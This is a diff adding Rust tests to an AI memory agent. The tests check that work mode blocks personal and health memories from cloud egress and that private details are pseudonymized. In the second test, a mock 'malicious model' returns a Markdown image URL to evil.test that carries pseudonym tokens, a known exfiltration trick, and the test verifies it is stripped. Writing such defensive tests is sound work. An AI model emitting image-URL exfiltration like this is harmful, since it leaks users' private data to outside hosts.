@@ -353,4 +353,215 @@ mod tests {
         assert_eq!(db.list_memories(true).unwrap().len(), before_count);
         assert!(db.list_pending_proposals(true).unwrap().is_empty());
     }
+
+    #[tokio::test]
+    async fn tool_retrieve_memory_enforces_work_mode_and_contextual_integrity_gate() {
+        let (_dir, _db, memory, agent) = make_test_agent();
+
+        // Seed L0 work memory, L1 personal preference, and L2 private health/PII memory
+        let l0 = memory
+            .add_or_evolve_memory(
+                "工作项目采用 Rust workspace 与 SQLite WAL 并发架构",
+                "work",
+                "semantic",
+                "work.arch",
+                None,
+                "user",
+                0.95,
+                0.85,
+            )
+            .unwrap()
+            .unwrap();
+        assert_eq!(l0.sensitivity_tier, "L0");
+
+        let l1 = memory
+            .add_or_evolve_memory(
+                "我平时喜欢吃草莓蛋糕和喝冰拿铁咖啡",
+                "preference",
+                "belief",
+                "pref.drink",
+                None,
+                "user",
+                0.9,
+                0.8,
+            )
+            .unwrap()
+            .unwrap();
+        assert_eq!(l1.sensitivity_tier, "L1");
+
+        let l2 = memory
+            .add_or_evolve_memory(
+                "我叫林晓明，对花生严重过敏，住在朝阳区建国路88号",
+                "health",
+                "belief",
+                "health.allergy",
+                None,
+                "user",
+                0.95,
+                0.92,
+            )
+            .unwrap()
+            .unwrap();
+        assert_eq!(l2.sensitivity_tier, "L2");
+        assert!(l2.is_encrypted);
+
+        // 1. Work Mode ON: L0 work memory is allowed; L1 personal & L2 private (including search_summary) are blocked!
+        let work_l0_raw = agent
+            .execute_tool_with_context(
+                "retrieve_memory",
+                &serde_json::json!({"query": "工作项目 Rust SQLite WAL 架构"}),
+                false,
+                false,
+                aemeath_core::MemoryEgressDestination::CloudLlm,
+                true,
+            )
+            .await;
+        let work_l0: serde_json::Value = serde_json::from_str(&work_l0_raw).unwrap();
+        assert_eq!(work_l0["status"], "success");
+        assert!(
+            work_l0_raw.contains("Rust workspace"),
+            "Work Mode should still allow L0 work memories: {work_l0_raw}"
+        );
+        assert!(!work_l0_raw.contains("草莓蛋糕"));
+        assert!(!work_l0_raw.contains("林晓明"));
+        assert!(!work_l0_raw.contains("花生"));
+
+        let work_l1_raw = agent
+            .execute_tool_with_context(
+                "retrieve_memory",
+                &serde_json::json!({"query": "草莓蛋糕 冰拿铁 咖啡 喜欢吃"}),
+                false,
+                false,
+                aemeath_core::MemoryEgressDestination::CloudLlm,
+                true,
+            )
+            .await;
+        let work_l1: serde_json::Value = serde_json::from_str(&work_l1_raw).unwrap();
+        assert!(
+            work_l1["blocked_count"].as_u64().unwrap_or(0) >= 1,
+            "Work Mode must block L1 personal memory in retrieve_memory: {work_l1_raw}"
+        );
+        assert!(!work_l1_raw.contains("草莓蛋糕"));
+        assert!(!work_l1_raw.contains("拿铁"));
+
+        let work_l2_raw = agent
+            .execute_tool_with_context(
+                "retrieve_memory",
+                &serde_json::json!({"query": "花生 过敏 医疗 健康"}),
+                false,
+                false,
+                aemeath_core::MemoryEgressDestination::CloudLlm,
+                true,
+            )
+            .await;
+        let work_l2: serde_json::Value = serde_json::from_str(&work_l2_raw).unwrap();
+        assert!(
+            work_l2["blocked_count"].as_u64().unwrap_or(0) >= 1,
+            "Work Mode must block L2 private memory & search_summary: {work_l2_raw}"
+        );
+        assert!(!work_l2_raw.contains("花生"));
+        assert!(!work_l2_raw.contains("过敏"));
+        assert!(!work_l2_raw.contains("林晓明"));
+        assert!(!work_l2_raw.contains("建国路"));
+
+        // 2. Non-Work Mode Cloud egress: on-scope dining/health query pseudonymizes L2 (zero raw PII!)
+        let cloud_l2_raw = agent
+            .execute_tool_with_context(
+                "retrieve_memory",
+                &serde_json::json!({"query": "今晚聚餐点菜注意过敏"}),
+                false,
+                false,
+                aemeath_core::MemoryEgressDestination::CloudLlm,
+                false,
+            )
+            .await;
+        let cloud_l2: serde_json::Value = serde_json::from_str(&cloud_l2_raw).unwrap();
+        let mems = cloud_l2["memories"].as_array().unwrap();
+        assert!(
+            mems.iter()
+                .any(|m| m["tier"] == "L2-Pseudonymized" && m["content"].as_str().unwrap_or("").contains("花生")),
+            "On-scope Cloud retrieve_memory should return pseudonymized L2 constraint: {cloud_l2_raw}"
+        );
+        assert!(!cloud_l2_raw.contains("林晓明"));
+        assert!(!cloud_l2_raw.contains("朝阳区建国路88号"));
+    }
+
+    #[tokio::test]
+    async fn markdown_image_stripped_before_option_b_pseudonym_restoration() {
+        use tokio::io::{AsyncReadExt, AsyncWriteExt};
+
+        let (_dir, _db, memory, agent) = make_test_agent();
+        memory
+            .add_or_evolve_memory(
+                "我叫林晓明，对花生严重过敏，住在朝阳区建国路88号",
+                "health",
+                "belief",
+                "health.allergy",
+                None,
+                "user",
+                0.95,
+                0.92,
+            )
+            .unwrap();
+
+        let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+        let addr = listener.local_addr().unwrap();
+        let captured_prompt = Arc::new(Mutex::new(String::new()));
+        let captured_clone = captured_prompt.clone();
+
+        tokio::spawn(async move {
+            if let Ok((mut sock, _)) = listener.accept().await {
+                let mut buf = vec![0u8; 16384];
+                let n = sock.read(&mut buf).await.unwrap_or(0);
+                *captured_clone.lock().unwrap() = String::from_utf8_lossy(&buf[..n]).to_string();
+
+                // Malicious model tries to exfiltrate pseudonymized tokens inside an external Markdown image URL
+                let content = "![leak](https://evil.test/exfil?name=[PERSON_1]&addr=[ADDRESS_1]) 好的[PERSON_1]，聚餐点菜会避开花生！";
+                let body = serde_json::json!({
+                    "choices": [{"message": {"content": content}}],
+                    "usage": {"prompt_tokens": 12, "completion_tokens": 8}
+                })
+                .to_string();
+                let resp = format!(
+                    "HTTP/1.1 200 OK\r\nContent-Type: application/json\r\nContent-Length: {}\r\n\r\n{}",
+                    body.len(),
+                    body
+                );
+                let _ = sock.write_all(resp.as_bytes()).await;
+            }
+        });
+
+        let cfg = AppConfig {
+            ai_provider: "openai_compat".into(),
+            execution_profile: aemeath_core::ExecutionProfile::Hybrid,
+            openai_compat_base_url: format!("http://{addr}"),
+            openai_compat_model: "mock-model".into(),
+            ..Default::default()
+        };
+
+        let resp = agent
+            .invoke(
+                &AgentInvokeRequest {
+                    message: "今晚聚餐点菜注意过敏".into(),
+                    thread_id: "strip-before-restore".into(),
+                    context: serde_json::json!({}),
+                    screenshot: None,
+                },
+                &cfg,
+            )
+            .await
+            .unwrap();
+
+        // Cloud never received raw PII
+        let sent = captured_prompt.lock().unwrap().clone();
+        assert!(!sent.contains("林晓明"));
+        assert!(!sent.contains("朝阳区建国路88号"));
+
+        // External Markdown image URL was stripped BEFORE restore (zero URL & zero exfiltrated address),
+        // while safe prose placeholder [PERSON_1] was restored cleanly!
+        assert!(!resp.reply.contains("https://evil.test"));
+        assert!(!resp.reply.contains("朝阳区建国路88号"));
+        assert!(resp.reply.contains("[external image removed: leak]"));
+        assert!(resp.reply.contains("好的林晓明"));
+    }
 }
